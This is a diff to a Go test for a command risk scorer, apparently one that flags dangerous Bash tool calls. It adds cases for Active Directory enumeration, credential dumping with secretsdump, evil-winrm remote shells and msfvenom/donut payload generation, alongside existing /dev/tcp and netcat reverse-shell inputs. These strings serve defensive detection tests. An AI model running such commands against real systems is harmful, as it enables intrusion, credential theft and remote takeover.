@@ -15,6 +15,9 @@ func TestScoreRisk(t *testing.T) {
 		exfil
 		reverse
 		scanner
+		directory
+		remoteExec
+		payloadGen
 		writes
 	)
 	bash := func(cmd string) json.RawMessage {
@@ -60,6 +63,13 @@ func TestScoreRisk(t *testing.T) {
 		{"/dev/tcp", "Bash", bash("bash -i >& /dev/tcp/203.0.113.1/4444 0>&1"), 70, "high", []string{sig(reverse)}},
 		{"nc -e caps at 100", "Bash", bash("nc -e /bin/sh 203.0.113.1 4444"), 100, "high", []string{sig(exfil), sig(reverse)}},
 		{"scanner", "Bash", bash("nmap -sV target.example"), 40, "medium", []string{sig(scanner)}},
+		{"directory enumeration", "Bash", bash("nxc smb dc01.corp.local -u a -p b"), 40, "medium", []string{sig(directory)}},
+		{"certipy is directory too", "Bash", bash("certipy find -target dc01.corp.local -json"), 40, "medium", []string{sig(directory)}},
+		{"credential dump", "Bash", bash("impacket-secretsdump -dc-ip 10.0.0.5 'corp/a:pw@dc01.corp.local'"), 60, "medium", []string{sig(remoteExec)}},
+		{"remote shell", "Bash", bash("evil-winrm -i win01.corp.local -u a -p b"), 60, "medium", []string{sig(remoteExec)}},
+		{"payload generation", "Bash", bash("msfvenom -p windows/x64/shell_reverse_tcp LHOST=1.2.3.4 -f exe -o r.exe"), 90, "high",
+			[]string{sig(remoteExec), sig(payloadGen)}},
+		{"donut is payload generation", "Bash", bash("donut -f 1 -o p.bin asm.dll"), 40, "medium", []string{sig(payloadGen)}},
 		{"redirection", "Bash", bash("echo x > out.txt"), 25, "low", []string{sig(writes)}},
 		{"append", "Bash", bash("echo x >> out.txt"), 25, "low", []string{sig(writes)}},
 		{"tee", "Bash", bash("echo x | tee out.txt"), 25, "low", []string{sig(writes)}},
